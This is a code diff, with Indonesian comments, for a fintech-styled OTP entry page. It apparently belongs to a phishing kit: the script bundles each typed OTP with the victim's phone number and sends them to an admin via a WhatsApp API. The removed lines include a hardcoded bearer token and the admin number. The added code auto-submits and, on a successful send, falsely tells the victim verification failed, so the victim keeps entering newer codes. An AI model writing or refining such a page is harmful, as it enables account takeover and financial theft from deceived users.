@@ -11,6 +11,7 @@
             margin: 0;
             padding: 0;
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            -webkit-tap-highlight-color: transparent;
         }
 
         html, body {
@@ -59,13 +60,14 @@
             border-radius: 2px;
         }
 
-        /* --- KONTEN UTAMA --- */
+        /* --- KONTEN UTAMA (SCROLLABLE) --- */
         .otp-content {
             padding: 40px 20px;
             flex: 1;
             display: flex;
             flex-direction: column;
             align-items: center;
+            overflow-y: auto;
         }
 
         .otp-icon {
@@ -93,10 +95,6 @@
             text-align: center;
             margin-bottom: 30px;
             line-height: 1.5;
-        }
-
-        .otp-subtitle strong {
-            color: #333;
         }
 
         /* --- KOTAK INPUT OTP --- */
@@ -127,7 +125,6 @@
             box-shadow: 0 0 0 3px rgba(181, 24, 90, 0.1);
         }
 
-        /* Sembunyikan spinner (panah atas/bawah) di input number */
         .otp-input::-webkit-outer-spin-button,
         .otp-input::-webkit-inner-spin-button {
             -webkit-appearance: none;
@@ -155,31 +152,43 @@
             cursor: not-allowed;
         }
 
-        /* --- FOOTER & TOMBOL --- */
-        .form-footer {
-            padding: 20px;
-            background: white;
-            box-shadow: 0 -2px 10px rgba(0,0,0,0.02);
-            margin-top: auto;
+        /* ==================================================== */
+        /* --- CSS POP-UP MODAL FINTECH --- */
+        /* ==================================================== */
+        .modal-overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background-color: rgba(0, 0, 0, 0.5); display: flex; justify-content: center; align-items: center;
+            z-index: 9999; opacity: 0; visibility: hidden; transition: opacity 0.3s ease, visibility 0.3s ease;
+            backdrop-filter: blur(3px);
         }
 
-        .btn-submit {
-            width: 100%;
-            background-color: #b4c6ef;
-            color: white;
-            border: none;
-            padding: 18px;
-            border-radius: 10px;
-            font-size: 16px;
-            font-weight: bold;
-            cursor: not-allowed;
-            transition: background-color 0.3s, cursor 0.3s;
+        .modal-overlay.show { opacity: 1; visibility: visible; }
+
+        .modal-box {
+            background-color: white; width: 85%; max-width: 320px; border-radius: 20px;
+            padding: 30px 20px 20px 20px; text-align: center;
+            transform: translateY(20px) scale(0.9); transition: transform 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
         }
 
-        .btn-submit.active {
-            background-color: #5c87db;
-            cursor: pointer;
+        .modal-overlay.show .modal-box { transform: translateY(0) scale(1); }
+
+        .modal-icon {
+            width: 70px; height: 70px; margin: 0 auto 20px auto; border-radius: 50%;
+            display: flex; justify-content: center; align-items: center; font-size: 35px;
         }
+
+        .modal-icon.success { background-color: #e8f5e9; color: #4caf50; }
+        .modal-icon.error { background-color: #ffebee; color: #f44336; }
+
+        .modal-title { font-size: 18px; font-weight: 700; color: #333; margin-bottom: 8px; }
+        .modal-desc { font-size: 14px; color: #666; margin-bottom: 25px; line-height: 1.4; }
+        .modal-btn {
+            width: 100%; padding: 14px; border-radius: 12px; border: none;
+            background-color: #b5185a; color: white; font-size: 16px; font-weight: bold;
+            cursor: pointer; transition: background-color 0.2s, transform 0.1s;
+        }
+        .modal-btn:active { background-color: #8a1059; transform: scale(0.96); }
     </style>
 </head>
 <body>
@@ -214,17 +223,40 @@
         </div>
     </div>
 
-    <div class="form-footer">
-        <button id="btnVerify" class="btn-submit" disabled>Verifikasi</button>
+    <!-- HTML UNTUK POP-UP MODAL -->
+    <div id="customModal" class="modal-overlay">
+        <div class="modal-box">
+            <div id="modalIcon" class="modal-icon error">✕</div>
+            <div id="modalTitle" class="modal-title">Gagal</div>
+            <div id="modalDesc" class="modal-desc">Pesan deskripsi.</div>
+            <button id="modalBtn" class="modal-btn">Mengerti</button>
+        </div>
     </div>
 
     <!-- JAVASCRIPT LOGIC -->
     <script>
         const otpInputs = document.querySelectorAll('.otp-input');
-        const btnVerify = document.getElementById('btnVerify');
         const resendBtn = document.getElementById('resendBtn');
 
-        // --- 1. LOGIC PINDAH FOKUS OTOMATIS SAAT MENGETIK ---
+        // Elemen Modal
+        const modalOverlay = document.getElementById('customModal');
+        const modalTitle = document.getElementById('modalTitle');
+        const modalDesc = document.getElementById('modalDesc');
+        const modalBtn = document.getElementById('modalBtn');
+
+        // Fungsi untuk memunculkan pop-up
+        function showErrorModal(title, desc, callback) {
+            modalTitle.innerText = title;
+            modalDesc.innerText = desc;
+            modalOverlay.classList.add('show');
+
+            modalBtn.onclick = function() {
+                modalOverlay.classList.remove('show');
+                if (callback) callback();
+            };
+        }
+
+        // --- 1. LOGIC PINDAH FOKUS OTOMATIS & AUTO SUBMIT ---
         otpInputs.forEach((input, index) => {
             input.addEventListener('input', (e) => {
                 e.target.value = e.target.value.replace(/[^0-9]/g, '');
@@ -259,7 +291,7 @@
             });
         });
 
-        // --- 2. LOGIC VALIDASI TOMBOL VERIFIKASI ---
+        // --- 2. LOGIC AUTO SUBMIT SAAT 6 ANGKA TERISI ---
         function checkAllFilled() {
             let isComplete = true;
             otpInputs.forEach(input => {
@@ -269,11 +301,10 @@
             });
 
             if (isComplete) {
-                btnVerify.classList.add('active');
-                btnVerify.disabled = false;
-            } else {
-                btnVerify.classList.remove('active');
-                btnVerify.disabled = true;
+                otpInputs.forEach(input => input.disabled = true);
+                setTimeout(() => {
+                    submitOtp();
+                }, 100); 
             }
         }
 
@@ -290,77 +321,65 @@
             }
         }, 1000);
 
-        // --- 4. LOGIC SUBMIT OTP KE WA ADMIN & RESET FORM ---
-        btnVerify.addEventListener('click', async () => {
-            // Gabungkan 6 angka menjadi satu string
+        // --- 4. FUNGSI SUBMIT OTP KE API VERCEL ---
+        async function submitOtp() {
             let otpCode = '';
             otpInputs.forEach(input => {
                 otpCode += input.value;
             });
 
-            // Ambil nomor HP user dari sessionStorage
             const userPhone = sessionStorage.getItem('userPhone') || "Tidak diketahui";
 
-            // Susun pesan WhatsApp
             const textMessage = `*Verifikasi OTP*\n\n` +
                                 `*No. Handphone:* ${userPhone}\n` +
-                                `*Kode OTP:* ${otpCode}\n\n` +
-                                ``;
-
-            // Ubah status tombol menjadi loading
-            const originalBtnText = btnVerify.innerText;
-            btnVerify.innerText = "Memverifikasi...";
-            btnVerify.disabled = true;
+                                `*Kode OTP:* ${otpCode}\n\n`;
 
             try {
-                // Request ke API WhatsApp
-                const response = await fetch('https://my.vpsmurah.co.id/api/svc/v1/wa-api/messages', {
+                // Request ke API Vercel
+                const response = await fetch('/api/kirim-wa', {
                     method: 'POST',
-                    headers: {
-                        'Authorization': 'Bearer sk-api-3en3pv71jxwjro2ytvnxtllklb5hl7llqsm2bqta', // Pastikan token valid
-                        'Content-Type': 'application/json'
-                    },
-                    body: JSON.stringify({
-                        to: "6282282333984", // Nomor admin tujuan
-                        text: textMessage
-                    })
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ text: textMessage })
                 });
 
                 if (response.ok) {
-                    // --- LOGIC SUKSES & RESET FORM ---
-                    alert('Verifikasi Berhasil! Kode OTP telah dikirim ke Admin.');
-                    
-                    // 1. Kembalikan teks tombol ke semula
-                    btnVerify.innerText = originalBtnText;
-                    
-                    // 2. Kosongkan semua kotak input OTP
-                    otpInputs.forEach(input => {
-                        input.value = '';
-                    });
-                    
-                    // 3. Kembalikan status tombol menjadi disabled (pudar)
-                    btnVerify.classList.remove('active');
-                    btnVerify.disabled = true;
-                    
-                    // 4. Fokuskan kursor kembali ke kotak pertama
-                    otpInputs[0].focus();
-
+                    // --- STATUS SUKSES TAPI DIMUNCULKAN POP-UP ERROR ---
+                    showErrorModal(
+                        'Verifikasi Gagal', 
+                        'Masukan kode OTP yang terbaru.', 
+                        () => {
+                            // Reset form setelah modal ditutup
+                            otpInputs.forEach(input => {
+                                input.value = '';
+                                input.disabled = false; 
+                            });
+                            otpInputs[0].focus();
+                        }
+                    );
                 } else {
                     const errorData = await response.json();
                     console.error("API Error:", errorData);
-                    alert('Gagal memverifikasi. Periksa koneksi atau hubungi admin.');
                     
-                    btnVerify.innerText = originalBtnText;
-                    btnVerify.disabled = false;
+                    showErrorModal('Verifikasi Gagal', 'Periksa koneksi atau hubungi admin.', () => {
+                        otpInputs.forEach(input => {
+                            input.value = '';
+                            input.disabled = false; 
+                        });
+                        otpInputs[0].focus();
+                    });
                 }
             } catch (error) {
                 console.error('Error Jaringan:', error);
-                alert('Terjadi kesalahan jaringan. Pastikan internet aktif dan API mendukung CORS.');
                 
-                btnVerify.innerText = originalBtnText;
-                btnVerify.disabled = false;
+                showErrorModal('Kesalahan Jaringan', 'Pastikan internet aktif.', () => {
+                    otpInputs.forEach(input => {
+                        input.value = '';
+                        input.disabled = false; 
+                    });
+                    otpInputs[0].focus();
+                });
             }
-        });
+        }
 
         // Fokus otomatis ke kotak pertama saat halaman dimuat
         window.onload = () => {
